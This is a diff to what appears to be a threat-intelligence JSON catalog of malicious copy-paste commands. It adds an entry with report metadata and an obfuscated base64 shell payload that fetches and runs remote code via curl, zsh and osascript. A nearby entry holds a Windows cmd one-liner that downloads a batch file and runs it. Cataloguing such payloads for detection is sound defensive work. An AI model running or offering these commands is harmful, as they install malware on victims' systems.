@@ -727,6 +727,19 @@
     ]
   },
   {
+    "Pattern": "_ca26=3e32a9;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC83ZTgxMGU1YmE1YTY5MjhkMGU5N2FiNmU2MzU4YzU3MTEwOGIxOTcyN2I1MDM0YjE2MDQ5ZmJkYTQxODBmODhiJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-08T07:37:52.877000+00:00",
+    "LastSeen": "2026-12-08T07:37:52.877000+00:00",
+    "ReportIds": [
+      "cmxee03q605880omlyzt76lvi"
+    ],
+    "PayloadExamples": [
+      "_ca26=3e32a9;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC83ZTgxMGU1YmE1YTY5MjhkMGU5N2FiNmU2MzU4YzU3MTEwOGIxOTcyN2I1MDM0YjE2MDQ5ZmJkYTQxODBmODhiJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\""
+    ]
+  },
+  {
     "Pattern": "cmd /c cd %APPDATA%\\Microsoft\\Windows&md Themes&cd Themes&(echo.url <URL>)|for %c in (c?rl.?xe)do @%c -K- -m90 -U : -sSL --http1.1 --ssl-no-revoke --proxy-anyauth -oz.bat&z.bat",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
